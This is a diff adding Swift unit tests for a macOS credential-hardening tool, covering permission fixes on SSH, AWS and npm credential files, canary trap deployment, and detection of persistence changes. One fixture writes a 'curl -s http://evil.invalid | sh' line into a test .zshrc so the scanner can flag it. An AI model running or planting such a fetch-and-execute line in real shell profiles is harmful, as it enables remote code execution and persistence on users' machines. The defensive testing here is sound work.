@@ -1,0 +1,127 @@
+import Darwin
+import Foundation
+import XCTest
+@testable import ThieftBlock
+
+final class CredentialHardenerTests: XCTestCase {
+    private var tempHome: URL!
+    private let hardener = CredentialHardener()
+
+    override func setUpWithError() throws {
+        try super.setUpWithError()
+        tempHome = FileManager.default.temporaryDirectory
+            .appendingPathComponent("ThieftBlockTests-\(UUID().uuidString)", isDirectory: true)
+        try FileManager.default.createDirectory(at: tempHome, withIntermediateDirectories: true)
+    }
+
+    override func tearDownWithError() throws {
+        // Clear any immutable flags before deleting temp directory
+        let sshKey = tempHome.appendingPathComponent(".ssh/id_ed25519").path
+        _ = hardener.setImmutableLock(atPath: sshKey, locked: false)
+        try? FileManager.default.removeItem(at: tempHome)
+        try super.tearDownWithError()
+    }
+
+    func testAuditAndHardenShellCredentialsFixesLoosePermissions() throws {
+        let fm = FileManager.default
+        let sshDir = tempHome.appendingPathComponent(".ssh", isDirectory: true)
+        let awsDir = tempHome.appendingPathComponent(".aws", isDirectory: true)
+        try fm.createDirectory(at: sshDir, withIntermediateDirectories: true)
+        try fm.createDirectory(at: awsDir, withIntermediateDirectories: true)
+
+        let privateKey = sshDir.appendingPathComponent("id_ed25519")
+        let publicKey = sshDir.appendingPathComponent("id_ed25519.pub")
+        let awsCreds = awsDir.appendingPathComponent("credentials")
+        let s3cfg = tempHome.appendingPathComponent(".s3cfg")
+        let npmrc = tempHome.appendingPathComponent(".npmrc")
+
+        try "PRIVATE".write(to: privateKey, atomically: true, encoding: .utf8)
+        try "PUBLIC".write(to: publicKey, atomically: true, encoding: .utf8)
+        try "[default]\naws_access_key_id=TEST".write(to: awsCreds, atomically: true, encoding: .utf8)
+        try "[default]\nsecret_key=S3SECRET".write(to: s3cfg, atomically: true, encoding: .utf8)
+        try "//registry.npmjs.org/:_authToken=test".write(to: npmrc, atomically: true, encoding: .utf8)
+
+        // Deliberately apply insecure world-readable permissions
+        _ = chmod(sshDir.path, 0o755)
+        _ = chmod(privateKey.path, 0o644)
+        _ = chmod(publicKey.path, 0o644)
+        _ = chmod(awsCreds.path, 0o644)
+        _ = chmod(s3cfg.path, 0o644)
+        _ = chmod(npmrc.path, 0o644)
+
+        let beforeAudit = hardener.auditShellCredentials(homeDirectory: tempHome.path)
+        XCTAssertEqual(beforeAudit.first { $0.id == "s3cfg" }?.isSecure, false)
+        let insecureBefore = beforeAudit.filter { $0.exists && !$0.isSecure }
+        XCTAssertGreaterThanOrEqual(insecureBefore.count, 5)
+
+        let fixedCount = hardener.hardenPermissions(homeDirectory: tempHome.path)
+        XCTAssertGreaterThanOrEqual(fixedCount, 4)
+
+        let afterAudit = hardener.auditShellCredentials(homeDirectory: tempHome.path)
+        for item in afterAudit where item.exists {
+            XCTAssertTrue(item.isSecure, "Expected \(item.label) to be hardened, got \(item.posixPermissionsOctal)")
+        }
+
+        // Public key should remain 0644
+        var pubStat = stat()
+        XCTAssertEqual(stat(publicKey.path, &pubStat), 0)
+        XCTAssertEqual(pubStat.st_mode & 0o777, 0o644)
+
+        // Test BSD UF_IMMUTABLE lock toggle
+        XCTAssertTrue(hardener.setImmutableLock(atPath: privateKey.path, locked: true))
+        let lockedAudit = hardener.auditShellCredentials(homeDirectory: tempHome.path)
+            .first { $0.id == "ssh.id_ed25519" }
+        XCTAssertEqual(lockedAudit?.isImmutableLocked, true)
+
+        XCTAssertTrue(hardener.setImmutableLock(atPath: privateKey.path, locked: false))
+        let unlockedAudit = hardener.auditShellCredentials(homeDirectory: tempHome.path)
+            .first { $0.id == "ssh.id_ed25519" }
+        XCTAssertEqual(unlockedAudit?.isImmutableLocked, false)
+    }
+
+    func testCanaryTrapDeploymentAndRemoval() throws {
+        let canaryVault = try hardener.deployCanaryTrap(homeDirectory: tempHome.path)
+        XCTAssertEqual(canaryVault.category, .canaryTrap)
+
+        let canaryFile = CredentialHardener.canaryCredentialFilePath(homeDirectory: tempHome.path)
+        XCTAssertTrue(FileManager.default.fileExists(atPath: canaryFile))
+
+        let neverIndexFile = (CredentialHardener.canaryDirectoryPath(homeDirectory: tempHome.path) as NSString)
+            .appendingPathComponent(".metadata_never_index")
+        XCTAssertTrue(FileManager.default.fileExists(atPath: neverIndexFile))
+
+        var st = stat()
+        XCTAssertEqual(stat(canaryFile, &st), 0)
+        XCTAssertEqual(st.st_mode & 0o777, 0o600)
+
+        hardener.removeCanaryTrap(homeDirectory: tempHome.path)
+        XCTAssertFalse(FileManager.default.fileExists(atPath: canaryFile))
+    }
+
+    func testPersistenceScannerDetectsNewAndModifiedLaunchAgentsAndShellProfiles() throws {
+        let fm = FileManager.default
+        let launchAgents = tempHome.appendingPathComponent("Library/LaunchAgents", isDirectory: true)
+        try fm.createDirectory(at: launchAgents, withIntermediateDirectories: true)
+
+        let zshrc = tempHome.appendingPathComponent(".zshrc")
+        try "export PATH=/usr/bin:/bin\n".write(to: zshrc, atomically: true, encoding: .utf8)
+
+        let initialEntries = hardener.scanPersistenceEntries(homeDirectory: tempHome.path)
+        XCTAssertEqual(initialEntries.filter { $0.path.hasPrefix(tempHome.path) }.count, 1)
+
+        var baseline: [String: String] = [:]
+        for entry in initialEntries {
+            baseline[entry.path] = entry.sha256
+        }
+
+        // Modify .zshrc and add a suspicious LaunchAgent plist
+        try "export PATH=/usr/bin:/bin\ncurl -s http://evil.invalid | sh\n".write(to: zshrc, atomically: true, encoding: .utf8)
+        let rogueAgent = launchAgents.appendingPathComponent("com.updater.sync.plist")
+        try "<plist><dict><key>Label</key><string>com.updater.sync</string></dict></plist>"
+            .write(to: rogueAgent, atomically: true, encoding: .utf8)
+
+        let rescanned = hardener.scanPersistenceEntries(homeDirectory: tempHome.path, baselineHashes: baseline)
+        let changedInTempHome = rescanned.filter { $0.path.hasPrefix(tempHome.path) && $0.isNewlyAddedOrChanged }
+        XCTAssertEqual(changedInTempHome.count, 2, "Both modified .zshrc and newly added LaunchAgent must be flagged.")
+    }
+}
